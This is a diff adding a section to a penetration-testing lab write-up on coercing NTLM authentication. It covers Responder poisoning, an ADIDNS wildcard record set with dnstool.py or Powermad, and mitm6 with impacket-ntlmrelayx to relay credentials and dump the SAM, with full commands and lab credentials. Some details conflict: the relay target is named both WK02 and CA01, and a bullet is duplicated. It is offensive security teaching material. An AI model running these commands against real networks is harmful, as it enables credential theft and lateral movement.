@@ -225,4 +225,181 @@ Now this will trigger a connection back to our fake smb server , then we'll rela
 
 We see that we get the sam of that machine . 
 
+So far we did a bit of a speedrun , we logged into the machine ourselves and typed a fake share to force the auth . But in a real engagement u won't be sitting at the victim's keyboard :) so the real question is : **how does that NTLM auth come to us on its own ?**
+
+There are plenty of ways to get back an NTLMV2 Response, for now i only know 4 categories : 
+
+
+## What causes the Callback? 
+
+
+### Accidents : 
+
+This is the Responder game we already played. Windows, when it can't resolve a name through DNS, falls back to broadcasting on LLMNR, NBT-NS and mDNS, basically shouting "does anyone know who fileserver is?" to the whole subnet. We answer "yeah that's me :)", the victim connects and authenticates. And you don't need anyone to mistype anything, this happens on its own all day long:
+
+- mapped drives reconnecting at logon to a server that got renamed or decommissioned
+- logon scripts pointing at a dead host
+- WPAD every Windows box auto-hunts for a proxy by looking up wpad, and if it's not in DNS, guess who answers
+- just general typos and stale shortcuts flying around a messy network
+
+So in practice we start Responder, and let it run until we get some hashes :) 
+
+For example someones tries accessing the share of the DC01, but instead of DC01 he typed DC10 or something else that is a typo : 
+
+<img width="974" height="619" alt="image" src="https://github.com/user-attachments/assets/45fc40b6-13de-412d-87e7-5897b93336b3" />
+
+The best part is he doesn't even need to authenticate, back on our Responder we see that we catch his NTLMV2 response that way . 
+
+<img width="1695" height="468" alt="image" src="https://github.com/user-attachments/assets/ca52c4b9-9c72-4c4d-a6de-f6d0bcf989e0" />
+
+
+### Abusing DNS and IPV6 : 
+
+#### DNS Wildcard
+
+Any authed user can add (not overwrite) a DNS node, so we add a * wildcard --> every name that doesn't already exist resolves to us, through real DNS.
+
+**1/ First We add the Wildcard record :**
+
+```bash
+dnstool.py -u '2sec.local\test' -p 'Password@123' --action add --record '*' --data 10.10.10.1 --type A 10.10.10.10
+
+# From A windows Joined Box , we can use PowerMad : 
+Import-Module .\Powermad.ps1
+New-ADIDNSNode -Node * -Data 10.10.10.1
+``` 
+
+<img width="1857" height="363" alt="image" src="https://github.com/user-attachments/assets/cd6e1c20-fc12-4c10-9105-f1137267110e" />
+
+**2/ We Verify it works**
+
+```bash
+dnstool.py -u '2sec.local\test' -p 'Password@123' --action query --record '*' 10.10.10.10
+# Or : 
+nslookup thishostdoesnotexist.2sec.local 10.10.10.10 
+```
+
+<img width="1823" height="804" alt="image" src="https://github.com/user-attachments/assets/bb1b9ba0-ad7f-4560-b022-da85f35ed21e" />
+
+This will work even with LLMNR and NBTS disabled. 
+
+**3/ We wait for the auth**
+
+First we disable the LLMNR and NTBS 
+
+<img width="1340" height="399" alt="image" src="https://github.com/user-attachments/assets/c8f5b86c-2666-4ee7-a08a-76d8dc081d95" />
+
+From there we launch our responder : 
+
+```bash
+responder -I virbr-lab
+```
+
+From there we wait , say someone tried to access something and somehow mistyped it, the wildcard will resolve back to us :) 
+
+<img width="754" height="304" alt="image" src="https://github.com/user-attachments/assets/246ab939-7159-4821-ae92-9aa96716eb88" />
+
+All he needs to do is type the path — the moment Explorer tries to autocomplete the shares , it opens an SMB connection and we catch the NTLMv2 , no Enter needed :)
+
+<img width="1361" height="569" alt="image" src="https://github.com/user-attachments/assets/f7b0956e-e298-45db-93b3-b5d33d822ac7" />
+
+**4/ Cleanup after :)**
+
+```bash
+dnstool.py -u '2sec.local\test' -p 'Password@123' --action remove --record '*' --data 10.10.10.1 --type A 10.10.10.10
+
+# Cleanup from PS: 
+Remove-ADIDNSNode -Node *
+```
+
+<img width="1913" height="316" alt="image" src="https://github.com/user-attachments/assets/1e4dd711-49f4-4959-a883-1a08f88b9cd8" />
+
+
+#### IPV6 Abuse : 
+
+This one's a different thing from poisoning. We're not waiting for someone to mistype anything, we straight up hijack **name resolution for the whole subnet**. And it all comes down to one lazy default nobody thinks about: **IPv6**.
+
+Here's the thing : every modern Windows box ships with IPv6 enabled and preferred over IPv4. But almost no internal network actually uses IPv6, which means no one set up a DHCPv6 server. So all day long, these Windows machines are basically shouting **"hey, is there an IPv6 router out there? anyone wanna give me an IPv6 config?"** into the void, and nothing ever answers.
+
+That's the gap mitm6 abuses. We answer those DHCPv6 requests, and when we do, we hand the victim two things:
+
+- 1/ an IPv6 address (so now it can talk IPv6), and
+- 2/ **ourselves as its DNS server.**
+
+And since Windows prefers **IPv6**, the victim now sends its DNS queries to us. 
+
+From there we selectively answer, the big prize being WPAD : every Windows box auto-hunts for a proxy config, so we answer that lookup, feed it a wpad.dat that says **"route all your web traffic through me,"** and the moment it makes any HTTP request, its NTLM auth comes flying to us, which we relay onward. No LLMNR, no broadcast, no typos needed, it just works because IPv6 was sitting there enabled and ignored.
+
+**1/ Frist we start our mitm6 (Our Rogue DHCP Server) :**
+
+```bash
+mitm6 -d 2sec.local -i virbr-lab
+```
+
+<img width="1551" height="394" alt="image" src="https://github.com/user-attachments/assets/425f0858-a44a-46b8-a282-5bbf48f2c5f1" />
+
+mitm6 is now sitting on the wire as a rogue DHCPv6 server , just listening . Every Windows box on the subnet keeps asking "anyone got an IPv6 config for me ?" on its own , all day . The second DC01 or WKS01 asks , mitm6 answers and hands it two things :
+
+- An IPv6 address , and us as its DNS server .
+- And us as its DNS server .
+
+From this point on , WKS01 sends all its DNS queries to us , the juicy one being the automatic wpad lookup . 
+
+So right now we own the victim's name resolution , but notice we haven't caught anything yet , mitm6 only spoofs the DNS answer ("wpad is me") , it doesn't actually serve the file or grab any auth . That's the second half of the setup .
+
+**2/ Fire the Relay :**
+
+```bash
+impacket-ntlmrelayx -6 -smb2support -t smb://10.10.10.80 -wh wpad.2sec.local -socks
+```
+
+*Quick Explanation :*
+
+-6 --> listen on IPv6 (that's where the victims will reach us now)
+-t smb://10.10.10.80 --> our signing-off target , WK02
+-wh wpad.2sec.local --> the WPAD hostname we serve ; mitm6 resolves it to us , the victim grabs our wpad.dat , and its HTTP auth lands here
+-socks --> park the session (drop this if u just want the auto SAM dump)
+
+<img width="1781" height="569" alt="image" src="https://github.com/user-attachments/assets/5f8101ca-9a15-47ac-b58a-c1d1633552cd" />
+
+Now the trap is fully set . **mitm6 (terminal 1)** feeds victims to us by owning their **DNS** , and **ntlmrelayx (terminal 2)** is the part that actually serves the **wpad.dat** , prompts for authentication , and relays whatever it catches to **WK02** . One half lures , the other half catches and forwards . Now we just wait .
+
+
+**3/ The victim walks in :**
+
+We don't touch anything , it all fires on its own . Here's the full chain the moment WKS01 does its next WPAD lookup (logon , or just the periodic WinHTTP check) :
+
+1. **WKS01** asks "where is wpad.2sec.local ?" --> **mitm6** answers **"that's me"**
+2. **WKS01** fetches **http://wpad.2sec.local/wpad.dat** from **ntlmrelayx** --> we hand it a proxy config that says **"route all your web traffic through me"**
+3. **WKS01** makes a web request through its new "proxy" (us) --> we reply **407 , authenticate please**
+4. Windows auto-sends the logged-in user's **NTLM** to its trusted proxy , no prompt , no click
+5. **ntlmrelayx** takes that auth and relays it straight to **WK02** over **SMB**
+
+And since the user logged into WKS01 is a Domain Admin (local admin on CA01) , the relay lands and dumps the SAM :)
+
+Either a user is browsing normally : 
+
+<img width="969" height="581" alt="image" src="https://github.com/user-attachments/assets/c3cb6ca8-882b-4a0a-9afe-51785b20b7d1" />
+
+Or once the machine reboots the machine account will be relayed automatically : 
+
+<img width="1944" height="1198" alt="image" src="https://github.com/user-attachments/assets/e0aac734-d3aa-41be-8810-0b9be6469dac" />
+
+**mitm6** catches the machine account automatically at logon:  grabbing an actual user is luck-of-the-draw and depends on user activity which is exactly why mitm6's real payoff is LDAP (machine-account delegation), not SMB."
+
+Now on the WKS01, if the logged in user makes a typo :  
+
+<img width="819" height="390" alt="image" src="https://github.com/user-attachments/assets/7c0144f4-cf28-48a9-8e70-fa8c14ef198a" />
+
+We'll get the NTLMV2 hash that will be relayed to the CA01 machine :
+
+<img width="1683" height="367" alt="image" src="https://github.com/user-attachments/assets/3cc0b994-e444-4c54-8a3e-d6e65bd3cad4" />
+
+If we check ntlmrelayx we see that we got admin rights this time : 
+
+<img width="1597" height="825" alt="image" src="https://github.com/user-attachments/assets/61094142-038b-4188-936b-cfe90eba48e3" />
+
+That's how we abuse IPV6 to coerce .
+
+
 
